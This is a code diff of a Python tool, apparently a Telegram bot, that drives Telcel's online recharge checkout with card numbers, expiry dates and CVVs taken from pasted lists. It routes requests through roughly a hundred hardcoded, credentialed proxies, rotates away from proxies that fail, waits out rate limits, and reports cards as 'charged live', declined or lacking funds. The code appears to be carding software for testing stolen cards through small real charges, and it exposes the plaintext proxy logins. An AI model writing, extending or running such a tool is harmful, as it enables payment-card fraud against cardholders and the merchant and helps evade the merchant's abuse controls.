@@ -30,17 +30,106 @@ RATE_LIMIT_EXTRA_SEG = 15
 MIN_RATE_LIMIT_WAIT = 68
 
 PROXIES = [
-    "http://xyssnzxv:rd6dalr5wybs@185.48.52.139:5731",
-    "http://xyssnzxv:rd6dalr5wybs@216.173.104.2:6139",
-    "http://xyssnzxv:rd6dalr5wybs@216.173.105.228:6085",
-    "http://xyssnzxv:rd6dalr5wybs@216.173.105.28:5885",
-    "http://xyssnzxv:rd6dalr5wybs@185.48.52.132:5724",
-    "http://xyssnzxv:rd6dalr5wybs@185.48.52.10:5602",
-    "http://xyssnzxv:rd6dalr5wybs@216.173.105.81:5938",
-    "http://xyssnzxv:rd6dalr5wybs@216.173.105.236:6093",
-    "http://xyssnzxv:rd6dalr5wybs@185.48.52.55:5647",
-    "http://xyssnzxv:rd6dalr5wybs@185.48.55.151:6627",
-    "http://xyssnzxv:rd6dalr5wybs@216.173.104.19:6156",
+    "http://Cdps9000:Vandam90@185.48.55.229:6705",
+    "http://Cdps9000:Vandam90@185.48.55.25:6501",
+    "http://Cdps9000:Vandam90@185.48.52.9:5601",
+    "http://Cdps9000:Vandam90@185.48.55.107:6583",
+    "http://Cdps9000:Vandam90@216.173.105.218:6075",
+    "http://Cdps9000:Vandam90@216.173.105.18:5875",
+    "http://Cdps9000:Vandam90@216.173.104.152:6289",
+    "http://Cdps9000:Vandam90@185.48.52.147:5739",
+    "http://Cdps9000:Vandam90@185.48.55.54:6530",
+    "http://Cdps9000:Vandam90@216.173.104.90:6227",
+    "http://Cdps9000:Vandam90@216.173.105.73:5930",
+    "http://Cdps9000:Vandam90@185.48.52.231:5823",
+    "http://Cdps9000:Vandam90@216.173.104.198:6335",
+    "http://Cdps9000:Vandam90@216.173.104.137:6274",
+    "http://Cdps9000:Vandam90@185.48.52.244:5836",
+    "http://Cdps9000:Vandam90@185.48.52.149:5741",
+    "http://Cdps9000:Vandam90@216.173.105.136:5993",
+    "http://Cdps9000:Vandam90@216.173.104.101:6238",
+    "http://Cdps9000:Vandam90@185.48.52.101:5693",
+    "http://Cdps9000:Vandam90@185.48.55.165:6641",
+    "http://Cdps9000:Vandam90@185.48.52.46:5638",
+    "http://Cdps9000:Vandam90@185.48.55.137:6613",
+    "http://Cdps9000:Vandam90@185.48.52.141:5733",
+    "http://Cdps9000:Vandam90@185.48.55.70:6546",
+    "http://Cdps9000:Vandam90@185.48.55.156:6632",
+    "http://Cdps9000:Vandam90@185.48.52.207:5799",
+    "http://Cdps9000:Vandam90@216.173.104.46:6183",
+    "http://Cdps9000:Vandam90@185.48.55.33:6509",
+    "http://Cdps9000:Vandam90@185.48.52.21:5613",
+    "http://Cdps9000:Vandam90@185.48.52.5:5597",
+    "http://Cdps9000:Vandam90@216.173.105.156:6013",
+    "http://Cdps9000:Vandam90@185.48.55.78:6554",
+    "http://Cdps9000:Vandam90@216.173.104.163:6300",
+    "http://Cdps9000:Vandam90@216.173.104.72:6209",
+    "http://Cdps9000:Vandam90@185.48.52.50:5642",
+    "http://Cdps9000:Vandam90@216.173.105.65:5922",
+    "http://Cdps9000:Vandam90@185.48.55.231:6707",
+    "http://Cdps9000:Vandam90@185.48.55.44:6520",
+    "http://Cdps9000:Vandam90@216.173.104.30:6167",
+    "http://Cdps9000:Vandam90@216.173.104.40:6177",
+    "http://Cdps9000:Vandam90@185.48.55.12:6488",
+    "http://Cdps9000:Vandam90@185.48.55.4:6480",
+    "http://Cdps9000:Vandam90@185.48.52.111:5703",
+    "http://Cdps9000:Vandam90@185.48.52.212:5804",
+    "http://Cdps9000:Vandam90@216.173.105.79:5936",
+    "http://Cdps9000:Vandam90@185.48.52.164:5756",
+    "http://Cdps9000:Vandam90@185.48.55.138:6614",
+    "http://Cdps9000:Vandam90@185.48.52.146:5738",
+    "http://Cdps9000:Vandam90@185.48.55.225:6701",
+    "http://Cdps9000:Vandam90@216.173.104.63:6200",
+    "http://Cdps9000:Vandam90@216.173.105.19:5876",
+    "http://Cdps9000:Vandam90@185.48.52.54:5646",
+    "http://Cdps9000:Vandam90@216.173.104.70:6207",
+    "http://Cdps9000:Vandam90@216.173.105.240:6097",
+    "http://Cdps9000:Vandam90@185.48.55.118:6594",
+    "http://Cdps9000:Vandam90@185.48.55.121:6597",
+    "http://Cdps9000:Vandam90@216.173.105.244:6101",
+    "http://Cdps9000:Vandam90@185.48.52.7:5599",
+    "http://Cdps9000:Vandam90@216.173.104.199:6336",
+    "http://Cdps9000:Vandam90@216.173.104.3:6140",
+    "http://Cdps9000:Vandam90@216.173.105.134:5991",
+    "http://Cdps9000:Vandam90@185.48.55.203:6679",
+    "http://Cdps9000:Vandam90@185.48.55.158:6634",
+    "http://Cdps9000:Vandam90@216.173.104.161:6298",
+    "http://Cdps9000:Vandam90@185.48.55.204:6680",
+    "http://Cdps9000:Vandam90@185.48.55.244:6720",
+    "http://Cdps9000:Vandam90@185.48.55.35:6511",
+    "http://Cdps9000:Vandam90@185.48.52.186:5778",
+    "http://Cdps9000:Vandam90@216.173.104.141:6278",
+    "http://Cdps9000:Vandam90@216.173.104.117:6254",
+    "http://Cdps9000:Vandam90@185.48.52.158:5750",
+    "http://Cdps9000:Vandam90@216.173.104.178:6315",
+    "http://Cdps9000:Vandam90@216.173.105.2:5859",
+    "http://Cdps9000:Vandam90@185.48.55.125:6601",
+    "http://Cdps9000:Vandam90@216.173.105.128:5985",
+    "http://Cdps9000:Vandam90@185.48.52.237:5829",
+    "http://Cdps9000:Vandam90@185.48.55.122:6598",
+    "http://Cdps9000:Vandam90@185.48.52.31:5623",
+    "http://Cdps9000:Vandam90@185.48.52.197:5789",
+    "http://Cdps9000:Vandam90@185.48.55.145:6621",
+    "http://Cdps9000:Vandam90@216.173.105.173:6030",
+    "http://Cdps9000:Vandam90@185.48.52.25:5617",
+    "http://Cdps9000:Vandam90@185.48.52.246:5838",
+    "http://Cdps9000:Vandam90@185.48.55.246:6722",
+    "http://Cdps9000:Vandam90@216.173.105.92:5949",
+    "http://Cdps9000:Vandam90@216.173.105.148:6005",
+    "http://Cdps9000:Vandam90@185.48.55.184:6660",
+    "http://Cdps9000:Vandam90@216.173.105.102:5959",
+    "http://Cdps9000:Vandam90@216.173.104.36:6173",
+    "http://Cdps9000:Vandam90@216.173.104.76:6213",
+    "http://Cdps9000:Vandam90@216.173.105.161:6018",
+    "http://Cdps9000:Vandam90@216.173.105.63:5920",
+    "http://Cdps9000:Vandam90@216.173.105.30:5887",
+    "http://Cdps9000:Vandam90@185.48.52.15:5607",
+    "http://Cdps9000:Vandam90@185.48.52.232:5824",
+    "http://Cdps9000:Vandam90@216.173.105.235:6092",
+    "http://Cdps9000:Vandam90@185.48.55.209:6685",
+    "http://Cdps9000:Vandam90@216.173.104.128:6265",
+    "http://Cdps9000:Vandam90@185.48.55.67:6543",
+    "http://Cdps9000:Vandam90@216.173.105.209:6066",
 ]
 
 logging.basicConfig(
@@ -63,6 +152,21 @@ BIN_PREFIXES = {
     "530691": "NU MEXICO CREDIT 🇲🇽",
     "557907": "SPIN BY OXXO DEBIT 🇲🇽",
 }
+
+
+def _es_error_proxy(texto: str) -> bool:
+    t = (texto or "").lower()
+    return any(
+        k in t
+        for k in (
+            "connect tunnel failed",
+            "response 402",
+            "response 407",
+            "proxy authentication",
+            "proxyconnect",
+            "could not resolve proxy",
+        )
+    )
 
 
 def generar_numero_mx() -> str:
@@ -91,17 +195,11 @@ def validar_linea(session: requests.Session, numero: str, bearer_token: str = ""
             if isinstance(data, dict) and (
                 data.get("perfil") or data.get("region") or data.get("valid")
             ):
-                logger.info(
-                    "    Perfil: %s | Región: %s",
-                    data.get("perfil", "N/A"),
-                    data.get("region", "N/A"),
-                )
                 return data
             return None
         if resp.status_code == 401:
             logger.warning("    Error: Sesión expirada. Se necesita token Bearer válido.")
             return None
-        logger.warning("    Respuesta: %s", resp.text[:200])
         return None
     except Exception as exc:
         logger.warning("    Error validando línea %s: %s", numero, exc)
@@ -182,11 +280,19 @@ class TelcelRunner:
         self.proxies = list(proxies or [])
         self.timeout = timeout
         self._proxy_idx = 0
+        self._proxies_muertos: set[str] = set()
 
-    def _next_proxy(self):
+    def _next_proxy_valido(self) -> str | None:
         if not self.proxies:
             return None
-        proxy = self.proxies[self._proxy_idx % len(self.proxies)]
+        total = len(self.proxies)
+        for _ in range(total):
+            proxy = self.proxies[self._proxy_idx % total]
+            self._proxy_idx += 1
+            if proxy not in self._proxies_muertos:
+                return proxy
+        self._proxies_muertos.clear()
+        proxy = self.proxies[self._proxy_idx % total]
         self._proxy_idx += 1
         return proxy
 
@@ -217,342 +323,371 @@ class TelcelRunner:
         card_type = detectar_card_type(pan)
         tag = f"[telcel:{pan[-4:] if pan else '????'}]"
 
-        proxy_url = self._next_proxy()
-        mdn, info_linea = (
-            (re.sub(r"\D", "", str(numero)), None)
-            if numero
-            else self.resolver_linea_valida(proxy_url)
-        )
-
         ua = "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/146.0.0.0 Safari/537.36"
         lang = "es-MX,es-419;q=0.9,es;q=0.8,en;q=0.7"
 
-        try:
-            async with AsyncSession(
-                impersonate="chrome146", timeout=self.timeout, proxy=proxy_url
-            ) as s:
-                url1 = "https://www.telcel.com/personas/compra-paquetes-y-recargas.html"
-                await s.get(
-                    url1,
-                    headers={
-                        "accept": "text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8",
-                        "accept-language": lang,
-                        "user-agent": ua,
-                    },
-                )
+        max_cambios = max(1, len(self.proxies))
+        ultimo_error = "sin acreditar saldo"
+        ultimo_mdn = re.sub(r"\D", "", str(numero)) if numero else ""
 
-                url2 = (
-                    "https://www.telcel.com/bin/telcelcom/payment/token"
-                    "?device=DESKTOP&module=PAQUETES_Y_RECARGAS"
-                    "&return_url=%2Fpersonas%2Fcompra-paquetes-y-recargas.html"
-                    "&family_keys=SIN_LIMITE"
-                )
-                r2 = await s.get(
-                    url2,
-                    headers={
-                        "accept": "*/*",
-                        "accept-language": lang,
-                        "referer": url1,
-                        "user-agent": ua,
-                    },
-                )
-                jwt = (r2.text or "").strip().strip('"')
-                if r2.status_code >= 400 or not jwt:
-                    return {
-                        "estado_oper": "failed",
-                        "mensaje_servicio": f"Token Telcel HTTP {r2.status_code} · MDN {mdn}",
-                        "tiempo_real_duran": f"{time.time() - ini:05.2f}",
-                        "monto": monto_final,
-                        "modo": "charge",
-                        "banco": banco,
-                        "intentos_usados": MAX_INTENTOS_POR_TARJETA,
-                    }
+        for _ in range(max_cambios):
+            proxy_url = self._next_proxy_valido()
+            mdn, info_linea = (
+                (re.sub(r"\D", "", str(numero)), None)
+                if numero
+                else self.resolver_linea_valida(proxy_url)
+            )
+            ultimo_mdn = mdn
+            try:
+                async with AsyncSession(
+                    impersonate="chrome146", timeout=self.timeout, proxy=proxy_url
+                ) as s:
+                    url1 = "https://www.telcel.com/personas/compra-paquetes-y-recargas.html"
+                    await s.get(
+                        url1,
+                        headers={
+                            "accept": "text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8",
+                            "accept-language": lang,
+                            "user-agent": ua,
+                        },
+                    )
 
-                await s.get(
-                    f"{TELCEL_BASE_URL}/payments/",
-                    headers={
-                        "accept": "text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8",
-                        "accept-language": lang,
-                        "referer": "https://www.telcel.com/",
-                        "user-agent": ua,
-                    },
-                )
+                    url2 = (
+                        "https://www.telcel.com/bin/telcelcom/payment/token"
+                        "?device=DESKTOP&module=PAQUETES_Y_RECARGAS"
+                        "&return_url=%2Fpersonas%2Fcompra-paquetes-y-recargas.html"
+                        "&family_keys=SIN_LIMITE"
+                    )
+                    r2 = await s.get(
+                        url2,
+                        headers={
+                            "accept": "*/*",
+                            "accept-language": lang,
+                            "referer": url1,
+                            "user-agent": ua,
+                        },
+                    )
+                    jwt = (r2.text or "").strip().strip('"')
+                    if r2.status_code >= 400 or not jwt:
+                        return {
+                            "estado_oper": "failed",
+                            "mensaje_servicio": f"Token Telcel HTTP {r2.status_code}",
+                            "mdn": mdn,
+                            "tiempo_real_duran": f"{time.time() - ini:05.2f}",
+                            "monto": monto_final,
+                            "modo": "charge",
+                            "banco": banco,
+                            "intentos_usados": MAX_INTENTOS_POR_TARJETA,
+                        }
 
-                r4 = await s.get(
-                    f"{TELCEL_BASE_URL}/payments/config.json",
-                    headers={
-                        "accept": "*/*",
-                        "accept-language": lang,
-                        "referer": f"{TELCEL_BASE_URL}/payments/",
-                        "user-agent": ua,
-                    },
-                )
-                cfg4 = _safe_json(r4, 4)
-                pub_key = (
-                    cfg4.get("VITE_JSENCRYPT_KEY") if isinstance(cfg4, dict) else ""
-                )
+                    await s.get(
+                        f"{TELCEL_BASE_URL}/payments/",
+                        headers={
+                            "accept": "text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8",
+                            "accept-language": lang,
+                            "referer": "https://www.telcel.com/",
+                            "user-agent": ua,
+                        },
+                    )
 
-                r5 = await s.post(
-                    f"{TELCEL_BASE_URL}/api/services/validate/tokenServices",
-                    headers={
+                    r4 = await s.get(
+                        f"{TELCEL_BASE_URL}/payments/config.json",
+                        headers={
+                            "accept": "*/*",
+                            "accept-language": lang,
+                            "referer": f"{TELCEL_BASE_URL}/payments/",
+                            "user-agent": ua,
+                        },
+                    )
+                    cfg4 = _safe_json(r4, 4)
+                    pub_key = (
+                        cfg4.get("VITE_JSENCRYPT_KEY")
+                        if isinstance(cfg4, dict)
+                        else ""
+                    )
+
+                    r5 = await s.post(
+                        f"{TELCEL_BASE_URL}/api/services/validate/tokenServices",
+                        headers={
+                            "accept": "application/json",
+                            "accept-language": lang,
+                            "authorization": f"Bearer {jwt}",
+                            "content-type": "application/json",
+                            "origin": TELCEL_BASE_URL,
+                            "referer": f"{TELCEL_BASE_URL}/payments/",
+                            "user-agent": ua,
+                        },
+                        data="",
+                    )
+                    data5 = _safe_json(r5, 5)
+                    token = data5.get("token") if isinstance(data5, dict) else None
+                    if not token:
+                        return {
+                            "estado_oper": "failed",
+                            "mensaje_servicio": "Sin token de sesion",
+                            "mdn": mdn,
+                            "tiempo_real_duran": f"{time.time() - ini:05.2f}",
+                            "monto": monto_final,
+                            "modo": "charge",
+                            "banco": banco,
+                            "intentos_usados": MAX_INTENTOS_POR_TARJETA,
+                        }
+
+                    headers_api = {
                         "accept": "application/json",
                         "accept-language": lang,
-                        "authorization": f"Bearer {jwt}",
+                        "authorization": f"Bearer {token}",
                         "content-type": "application/json",
                         "origin": TELCEL_BASE_URL,
                         "referer": f"{TELCEL_BASE_URL}/payments/",
                         "user-agent": ua,
-                    },
-                    data="",
-                )
-                data5 = _safe_json(r5, 5)
-                token = data5.get("token") if isinstance(data5, dict) else None
-                if not token:
-                    return {
-                        "estado_oper": "failed",
-                        "mensaje_servicio": f"Sin token de sesion · MDN {mdn}",
-                        "tiempo_real_duran": f"{time.time() - ini:05.2f}",
-                        "monto": monto_final,
-                        "modo": "charge",
-                        "banco": banco,
-                        "intentos_usados": MAX_INTENTOS_POR_TARJETA,
                     }
 
-                headers_api = {
-                    "accept": "application/json",
-                    "accept-language": lang,
-                    "authorization": f"Bearer {token}",
-                    "content-type": "application/json",
-                    "origin": TELCEL_BASE_URL,
-                    "referer": f"{TELCEL_BASE_URL}/payments/",
-                    "user-agent": ua,
-                }
-
-                r6 = await s.post(
-                    f"{TELCEL_BASE_URL}/api/services/session/userInfo",
-                    headers=headers_api,
-                    data="",
-                )
-                data6 = _safe_json(r6, 6)
-                if isinstance(data6, dict) and data6.get("token"):
-                    headers_api["authorization"] = f"Bearer {data6['token']}"
-
-                r7 = await s.post(
-                    f"{TELCEL_BASE_URL}/api/services/payment/getFingerPrint",
-                    headers=headers_api,
-                    data="",
-                )
-                fp = _safe_json(r7, 7)
-
-                r8 = await s.post(
-                    f"{TELCEL_BASE_URL}/api/services/profile",
-                    headers=headers_api,
-                    json={"mdn": mdn},
-                )
-                prof_data = _safe_json(r8, 8)
-                perfil = (info_linea or {}).get("perfil") or (
-                    prof_data.get("perfil") if isinstance(prof_data, dict) else None
-                )
-                region = (info_linea or {}).get("region") or (
-                    prof_data.get("region") if isinstance(prof_data, dict) else None
-                )
-
-                await s.post(
-                    f"{TELCEL_BASE_URL}/api/services/profile/activePackages",
-                    headers=headers_api,
-                    json={"mdn": mdn},
-                )
-                await s.post(
-                    f"{TELCEL_BASE_URL}/api/services/profile/getLineStatus",
-                    headers=headers_api,
-                    json={"mdn": mdn, "region": region, "profile": perfil},
-                )
-                await s.post(
-                    f"{TELCEL_BASE_URL}/api/services/catalogue/familiesByProfile",
-                    headers=headers_api,
-                    json={"profile": perfil, "userType": "ANONYMOUS"},
-                )
-
-                r12 = await s.post(
-                    f"{TELCEL_BASE_URL}/api/services/catalogue/familiesByKeys",
-                    headers=headers_api,
-                    json={
-                        "familyKeys": ["SIN_LIMITE"],
-                        "profile": perfil,
-                        "userType": "ANONYMOUS",
-                        "activePackages": None,
-                    },
-                )
-                cat_data = _safe_json(r12, 12)
-                pool = [
-                    pkg
-                    for fam in (cat_data if isinstance(cat_data, list) else [])
-                    if fam.get("key") == "SIN_LIMITE"
-                    for pkg in fam.get("packages", [])
-                    if pkg.get("enabled")
-                    and int(pkg.get("price", -1)) == int(monto_final)
-                    and any(
-                        pm.get("methodKey") == "CARD"
-                        and pm.get("enabled")
-                        and pm.get("engine") == "VESTA"
-                        for pm in pkg.get("payMethods", [])
-                    )
-                ]
-                if not pool:
-                    return {
-                        "estado_oper": "failed",
-                        "mensaje_servicio": f"Sin paquete VESTA ${monto_final} · MDN {mdn}",
-                        "tiempo_real_duran": f"{time.time() - ini:05.2f}",
-                        "monto": monto_final,
-                        "modo": "charge",
-                        "banco": banco,
-                        "intentos_usados": MAX_INTENTOS_POR_TARJETA,
-                    }
-                pkg = pool[0]
-
-                r14 = await s.post(
-                    f"{TELCEL_BASE_URL}/api/services/catalogue/activationKeys",
-                    headers=headers_api,
-                    json={
-                        "profile": perfil,
-                        "engine": "VESTA",
-                        "methodKey": "CARD",
-                        "recurrent": False,
-                        "packageKey": pkg["key"],
-                        "userType": "ANONYMOUS",
-                    },
-                )
-                keys = _safe_json(r14, 14)
-
-                token_card = cifrar_rsa_pkcs1(
-                    pub_key, f'{{\n "card":"{pan}",\n "expDate":"{mm}/{yy2}"\n}}'
-                )
-                payload15 = {
-                    "isAuth": False,
-                    "service": {
-                        "type": "PAQUETE",
-                        "operationType": keys.get("operationType"),
-                        "productType": keys.get("productType"),
-                        "planType": keys.get("planType"),
-                        "productCode": str(keys.get("sku", "")),
-                        "mdn": mdn,
-                        "region": region,
-                        "tipoPerfil": perfil,
-                        "planName": pkg.get("name"),
-                        "idproduct": pkg.get("key"),
-                        "validity": pkg.get("expiration"),
-                    },
-                    "accountId": None,
-                    "email": "noesaasreldy@gmail.com",
-                    "fingerprint": {
-                        "organizationId": fp.get("organizationId"),
-                        "sessionId": fp.get("sessionId"),
-                        "webSession": fp.get("webSession"),
-                    },
-                    "postalCode": "09000",
-                    "isSavedCard": False,
-                    "cardType": card_type,
-                    "tokenCard": token_card,
-                    "lastDigits": pan[-4:],
-                }
-                r15 = await s.post(
-                    f"{TELCEL_BASE_URL}/api/services/recharge/prepareOrder",
-                    headers=headers_api,
-                    json=payload15,
-                )
-                logger.info("%s prepareOrder -> %s", tag, r15.status_code)
-
-                enc_cvv = cifrar_rsa_pkcs1(pub_key, cvv)
-                payload16 = {
-                    "generalInfo": {
-                        "mdn": mdn,
-                        "encryptedCvv": enc_cvv,
-                        "userName": "",
-                    },
-                    "vestaRequest": {
-                        "organizationId": fp.get("organizationId"),
-                        "sessionKey": fp.get("sessionId"),
-                        "webSessionId": fp.get("webSession"),
-                        "isRecurring": False,
-                    },
-                }
-
-                while True:
-                    intentos += 1
-                    r16 = await s.post(
-                        f"{TELCEL_BASE_URL}/api/services/recharge/confirmOrder",
+                    r6 = await s.post(
+                        f"{TELCEL_BASE_URL}/api/services/session/userInfo",
                         headers=headers_api,
-                        json=payload16,
+                        data="",
                     )
-                    if r16.status_code == 429 and intentos <= 2:
-                        await asyncio.sleep(
-                            max(MIN_RATE_LIMIT_WAIT, RATE_LIMIT_EXTRA_SEG)
-                        )
-                        continue
-                    break
+                    data6 = _safe_json(r6, 6)
+                    if isinstance(data6, dict) and data6.get("token"):
+                        headers_api["authorization"] = f"Bearer {data6['token']}"
 
-                try:
-                    body16 = r16.json()
-                except Exception:
-                    body16 = {}
-                if not isinstance(body16, dict):
-                    body16 = {}
-
-                msg_real = _limpiar_msg(
-                    body16.get("description")
-                    or body16.get("responseText")
-                    or body16.get("message")
-                    or body16.get("strCode")
-                    or ""
-                )
-                blob = (
-                    " ".join(
-                        str(body16.get(k) or "")
-                        for k in (
-                            "responseText",
-                            "description",
-                            "message",
-                            "strCode",
-                            "error",
-                        )
+                    r7 = await s.post(
+                        f"{TELCEL_BASE_URL}/api/services/payment/getFingerPrint",
+                        headers=headers_api,
+                        data="",
                     )
-                    .upper()
-                    .replace(" ", "_")
-                )
+                    fp = _safe_json(r7, 7)
 
-                if "TRANSACCION_EXITOSA" in blob:
-                    estado_final = "charged_live"
-                    msg_final = msg_real or f"Recarga ${monto_final} MXN aplicada a {mdn}"
-                elif "FONDOS_INSUFICIENTES" in blob:
-                    estado_final = "declined"
-                    msg_final = msg_real or f"Fondos insuficientes · MDN {mdn}"
-                elif "RECHAZO_BANCARIO" in blob:
-                    estado_final = "declined"
-                    msg_final = msg_real or f"Rechazo bancario · MDN {mdn}"
-                else:
-                    estado_final = "failed"
-                    msg_final = msg_real or f"sin acreditar saldo · MDN {mdn}"
+                    r8 = await s.post(
+                        f"{TELCEL_BASE_URL}/api/services/profile",
+                        headers=headers_api,
+                        json={"mdn": mdn},
+                    )
+                    prof_data = _safe_json(r8, 8)
+                    perfil = (info_linea or {}).get("perfil") or (
+                        prof_data.get("perfil")
+                        if isinstance(prof_data, dict)
+                        else None
+                    )
+                    region = (info_linea or {}).get("region") or (
+                        prof_data.get("region")
+                        if isinstance(prof_data, dict)
+                        else None
+                    )
 
-                return {
-                    "estado_oper": estado_final,
-                    "mensaje_servicio": str(msg_final)[:150],
-                    "tiempo_real_duran": f"{time.time() - ini:05.2f}",
-                    "monto": monto_final,
-                    "modo": "charge",
-                    "banco": banco,
-                    "intentos_usados": intentos,
-                }
-        except Exception as ex:
-            logger.exception("%s Error en TelcelRunner", tag)
-            return {
-                "estado_oper": "failed",
-                "mensaje_servicio": _limpiar_msg(ex) or "sin acreditar saldo",
-                "tiempo_real_duran": f"{time.time() - ini:05.2f}",
-                "monto": monto_final,
-                "modo": "charge",
-                "banco": banco,
-                "intentos_usados": max(intentos, MAX_INTENTOS_POR_TARJETA),
-            }
+                    await s.post(
+                        f"{TELCEL_BASE_URL}/api/services/profile/activePackages",
+                        headers=headers_api,
+                        json={"mdn": mdn},
+                    )
+                    await s.post(
+                        f"{TELCEL_BASE_URL}/api/services/profile/getLineStatus",
+                        headers=headers_api,
+                        json={"mdn": mdn, "region": region, "profile": perfil},
+                    )
+                    await s.post(
+                        f"{TELCEL_BASE_URL}/api/services/catalogue/familiesByProfile",
+                        headers=headers_api,
+                        json={"profile": perfil, "userType": "ANONYMOUS"},
+                    )
+
+                    r12 = await s.post(
+                        f"{TELCEL_BASE_URL}/api/services/catalogue/familiesByKeys",
+                        headers=headers_api,
+                        json={
+                            "familyKeys": ["SIN_LIMITE"],
+                            "profile": perfil,
+                            "userType": "ANONYMOUS",
+                            "activePackages": None,
+                        },
+                    )
+                    cat_data = _safe_json(r12, 12)
+                    pool = [
+                        pkg
+                        for fam in (cat_data if isinstance(cat_data, list) else [])
+                        if fam.get("key") == "SIN_LIMITE"
+                        for pkg in fam.get("packages", [])
+                        if pkg.get("enabled")
+                        and int(pkg.get("price", -1)) == int(monto_final)
+                        and any(
+                            pm.get("methodKey") == "CARD"
+                            and pm.get("enabled")
+                            and pm.get("engine") == "VESTA"
+                            for pm in pkg.get("payMethods", [])
+                        )
+                    ]
+                    if not pool:
+                        return {
+                            "estado_oper": "failed",
+                            "mensaje_servicio": f"Sin paquete VESTA ${monto_final}",
+                            "mdn": mdn,
+                            "tiempo_real_duran": f"{time.time() - ini:05.2f}",
+                            "monto": monto_final,
+                            "modo": "charge",
+                            "banco": banco,
+                            "intentos_usados": MAX_INTENTOS_POR_TARJETA,
+                        }
+                    pkg = pool[0]
+
+                    r14 = await s.post(
+                        f"{TELCEL_BASE_URL}/api/services/catalogue/activationKeys",
+                        headers=headers_api,
+                        json={
+                            "profile": perfil,
+                            "engine": "VESTA",
+                            "methodKey": "CARD",
+                            "recurrent": False,
+                            "packageKey": pkg["key"],
+                            "userType": "ANONYMOUS",
+                        },
+                    )
+                    keys = _safe_json(r14, 14)
+
+                    token_card = cifrar_rsa_pkcs1(
+                        pub_key,
+                        f'{{\n "card":"{pan}",\n "expDate":"{mm}/{yy2}"\n}}',
+                    )
+                    payload15 = {
+                        "isAuth": False,
+                        "service": {
+                            "type": "PAQUETE",
+                            "operationType": keys.get("operationType"),
+                            "productType": keys.get("productType"),
+                            "planType": keys.get("planType"),
+                            "productCode": str(keys.get("sku", "")),
+                            "mdn": mdn,
+                            "region": region,
+                            "tipoPerfil": perfil,
+                            "planName": pkg.get("name"),
+                            "idproduct": pkg.get("key"),
+                            "validity": pkg.get("expiration"),
+                        },
+                        "accountId": None,
+                        "email": "noesaasreldy@gmail.com",
+                        "fingerprint": {
+                            "organizationId": fp.get("organizationId"),
+                            "sessionId": fp.get("sessionId"),
+                            "webSession": fp.get("webSession"),
+                        },
+                        "postalCode": "09000",
+                        "isSavedCard": False,
+                        "cardType": card_type,
+                        "tokenCard": token_card,
+                        "lastDigits": pan[-4:],
+                    }
+                    r15 = await s.post(
+                        f"{TELCEL_BASE_URL}/api/services/recharge/prepareOrder",
+                        headers=headers_api,
+                        json=payload15,
+                    )
+                    logger.info("%s prepareOrder -> %s", tag, r15.status_code)
+
+                    enc_cvv = cifrar_rsa_pkcs1(pub_key, cvv)
+                    payload16 = {
+                        "generalInfo": {
+                            "mdn": mdn,
+                            "encryptedCvv": enc_cvv,
+                            "userName": "",
+                        },
+                        "vestaRequest": {
+                            "organizationId": fp.get("organizationId"),
+                            "sessionKey": fp.get("sessionId"),
+                            "webSessionId": fp.get("webSession"),
+                            "isRecurring": False,
+                        },
+                    }
+
+                    while True:
+                        intentos += 1
+                        r16 = await s.post(
+                            f"{TELCEL_BASE_URL}/api/services/recharge/confirmOrder",
+                            headers=headers_api,
+                            json=payload16,
+                        )
+                        if r16.status_code == 429 and intentos <= 2:
+                            await asyncio.sleep(
+                                max(MIN_RATE_LIMIT_WAIT, RATE_LIMIT_EXTRA_SEG)
+                            )
+                            continue
+                        break
+
+                    try:
+                        body16 = r16.json()
+                    except Exception:
+                        body16 = {}
+                    if not isinstance(body16, dict):
+                        body16 = {}
+
+                    msg_real = _limpiar_msg(
+                        body16.get("description")
+                        or body16.get("responseText")
+                        or body16.get("message")
+                        or body16.get("strCode")
+                        or ""
+                    )
+                    blob = (
+                        " ".join(
+                            str(body16.get(k) or "")
+                            for k in (
+                                "responseText",
+                                "description",
+                                "message",
+                                "strCode",
+                                "error",
+                            )
+                        )
+                        .upper()
+                        .replace(" ", "_")
+                    )
+
+                    if "TRANSACCION_EXITOSA" in blob:
+                        estado_final = "charged_live"
+                        msg_final = (
+                            msg_real or f"Recarga ${monto_final} MXN aplicada a {mdn}"
+                        )
+                    elif "FONDOS_INSUFICIENTES" in blob or "INSUFFICIENT_FUNDS" in blob:
+                        estado_final = "insufficient_funds"
+                        msg_final = msg_real or "Fondos insuficientes"
+                    elif "RECHAZO_BANCARIO" in blob or "DECLINED" in blob:
+                        estado_final = "declined"
+                        msg_final = msg_real or "Rechazo bancario"
+                    else:
+                        estado_final = "failed"
+                        msg_final = msg_real or "sin acreditar saldo"
+
+                    return {
+                        "estado_oper": estado_final,
+                        "mensaje_servicio": str(msg_final)[:150],
+                        "mdn": mdn,
+                        "tiempo_real_duran": f"{time.time() - ini:05.2f}",
+                        "monto": monto_final,
+                        "modo": "charge",
+                        "banco": banco,
+                        "intentos_usados": intentos,
+                    }
+            except Exception as ex:
+                err_txt = str(ex)
+                ultimo_error = _limpiar_msg(ex) or "sin acreditar saldo"
+                if proxy_url and _es_error_proxy(err_txt):
+                    self._proxies_muertos.add(proxy_url)
+                    logger.warning(
+                        "%s Proxy muerto (%s), rotando...", tag, proxy_url
+                    )
+                    continue
+                logger.exception("%s Error en TelcelRunner", tag)
+                break
+
+        return {
+            "estado_oper": "failed",
+            "mensaje_servicio": ultimo_error[:150],
+            "mdn": ultimo_mdn,
+            "tiempo_real_duran": f"{time.time() - ini:05.2f}",
+            "monto": monto_final,
+            "modo": "charge",
+            "banco": banco,
+            "intentos_usados": max(intentos, MAX_INTENTOS_POR_TARJETA),
+        }
 
     def iter_tarjetas(self, txt_cuerpo_raw, amount=None, numero=None):
         lineas = [l.strip() for l in (txt_cuerpo_raw or "").splitlines() if l.strip()]
@@ -583,20 +718,27 @@ app_telebot = telebot.TeleBot(BOT_TOKEN)
 
 def construir_salida_grafica(detalles, etiqueta_origen):
     estado = detalles.get("estado_oper", "failed")
+    monto = int(detalles.get("monto", 10))
+    importe_txt = f"${monto} MXN"
+    mdn = detalles.get("mdn") or "N/A"
+
     if estado == "charged_live":
         emoji = "🟢"
-        status_text = "LIVE CHARGED"
-        estado_label = "CHARGED LIVE"
+        status_text = f"APROBADA · CARGO ${monto} MXN"
+        estado_label = "APPROVED / CHARGED"
+    elif estado == "insufficient_funds":
+        emoji = "🟡"
